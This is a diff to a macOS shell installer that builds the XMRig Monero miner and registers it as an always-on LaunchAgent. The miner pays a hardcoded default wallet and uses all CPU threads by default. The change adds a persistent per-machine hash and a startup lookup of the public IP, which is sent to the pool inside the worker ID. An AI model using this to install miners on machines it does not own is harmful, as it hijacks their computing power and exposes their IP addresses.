@@ -19,9 +19,6 @@ DIR="${INSTALL_DIR:-$HOME/xmrig-moneroocean}"
 THREADS="${THREADS:-$(sysctl -n hw.logicalcpu)}"
 WALLET="${WALLET:-44ouQCW2Ui3L1hmocrE6GE73Nr8oeEHbEMpcp5m2iaJb5fhp9UutSmGM6ESXfTXdnXY6evtsCcz558NuauSUaibD24Frtn5}"
 POOL="${POOL:-gulf.moneroocean.stream:10512}"
-HOST="$(scutil --get LocalHostName 2>/dev/null || hostname -s)"
-HOST_HASH="$(printf '%s' "$HOST" | shasum -a 256 | awk '{print substr($1, 1, 12)}')"
-RIG_ID="${RIG_ID:-MAC-$HOST_HASH}"
 LABEL="com.moneroocean.xmrig"
 PLIST="$HOME/Library/LaunchAgents/$LABEL.plist"
 LOG_DIR="$HOME/Library/Logs/XMRig"
@@ -32,6 +29,19 @@ if [[ ! "$THREADS" =~ ^[1-9][0-9]*$ ]]; then
   exit 1
 fi
 case "$DIR" in /*) ;; *) echo "INSTALL_DIR deve ser um caminho absoluto." >&2; exit 1 ;; esac
+
+mkdir -p "$DIR/data"
+RIG_HASH_FILE="$DIR/data/worker-hash"
+if [[ ! -s "$RIG_HASH_FILE" ]]; then
+  uuidgen | tr -d '-' | tr '[:upper:]' '[:lower:]' | cut -c1-12 > "$RIG_HASH_FILE"
+  chmod 600 "$RIG_HASH_FILE"
+fi
+RIG_HASH="$(tr -cd 'a-f0-9' < "$RIG_HASH_FILE" | cut -c1-12)"
+if [[ ! "$RIG_HASH" =~ ^[a-f0-9]{12}$ ]]; then
+  echo "Hash local inválido em $RIG_HASH_FILE" >&2
+  exit 1
+fi
+RUNNER="$DIR/run-xmrig.sh"
 
 echo "==> Instalando dependências"
 brew install git cmake libuv openssl@3 hwloc pkg-config
@@ -48,6 +58,23 @@ cmake --build "$DIR/build" --parallel "$(sysctl -n hw.logicalcpu)"
 [[ -x "$DIR/build/xmrig" ]] || { echo "Binário não encontrado." >&2; exit 1; }
 
 mkdir -p "$HOME/Library/LaunchAgents" "$LOG_DIR"
+cat > "$RUNNER" <<'RUNNEREOF'
+#!/usr/bin/env bash
+set -euo pipefail
+IP="$(/usr/bin/curl -4 -fsS --max-time 10 https://api.ipify.org 2>/dev/null || true)"
+IP="${IP:-unknown}"
+exec "$XMRIG_PATH" \
+  -o "$XMRIG_POOL" \
+  -u "$XMRIG_WALLET" \
+  -p x \
+  --rig-id "MAC-$XMRIG_HASH@$IP" \
+  --threads="$XMRIG_THREADS" \
+  --keepalive \
+  --no-color \
+  --print-time=30
+RUNNEREOF
+chmod 0755 "$RUNNER"
+
 xml_escape() {
   printf '%s' "$1" | sed 's/\&/\&amp;/g; s/</\&lt;/g; s/>/\&gt;/g'
 }
@@ -59,17 +86,18 @@ cat > "$PLIST" <<PLISTEOF
   <key>Label</key><string>$LABEL</string>
   <key>ProgramArguments</key>
   <array>
-    <string>$(xml_escape "$DIR/build/xmrig")</string>
-    <string>-o</string><string>$(xml_escape "$POOL")</string>
-    <string>-u</string><string>$(xml_escape "$WALLET")</string>
-    <string>-p</string><string>x</string>
-    <string>--rig-id</string><string>$(xml_escape "$RIG_ID")</string>
-    <string>--threads=$THREADS</string>
-    <string>--keepalive</string>
-    <string>--no-color</string>
-    <string>--print-time=30</string>
+    <string>/bin/bash</string>
+    <string>$(xml_escape "$RUNNER")</string>
   </array>
   <key>WorkingDirectory</key><string>$(xml_escape "$DIR")</string>
+  <key>EnvironmentVariables</key>
+  <dict>
+    <key>XMRIG_PATH</key><string>$(xml_escape "$DIR/build/xmrig")</string>
+    <key>XMRIG_POOL</key><string>$(xml_escape "$POOL")</string>
+    <key>XMRIG_WALLET</key><string>$(xml_escape "$WALLET")</string>
+    <key>XMRIG_HASH</key><string>$RIG_HASH</string>
+    <key>XMRIG_THREADS</key><string>$THREADS</string>
+  </dict>
   <key>RunAtLoad</key><true/>
   <key>KeepAlive</key><true/>
   <key>ThrottleInterval</key><integer>15</integer>
@@ -84,6 +112,8 @@ launchctl enable "$DOMAIN/$LABEL"
 launchctl bootstrap "$DOMAIN" "$PLIST"
 launchctl kickstart -k "$DOMAIN/$LABEL"
 
-echo "Instalação configurada. Worker: $RIG_ID | Threads: $THREADS | Pool: $POOL"
+echo "Instalação configurada. Worker: MAC-$RIG_HASH@IP-PUBLICO | Threads: $THREADS | Pool: $POOL"
+echo "Hash salvo em: $RIG_HASH_FILE"
+echo "O IP público será consultado quando o minerador iniciar."
 echo "Log: $LOG_DIR/xmrig.log"
 echo "Inicialização automática ao entrar na conta."
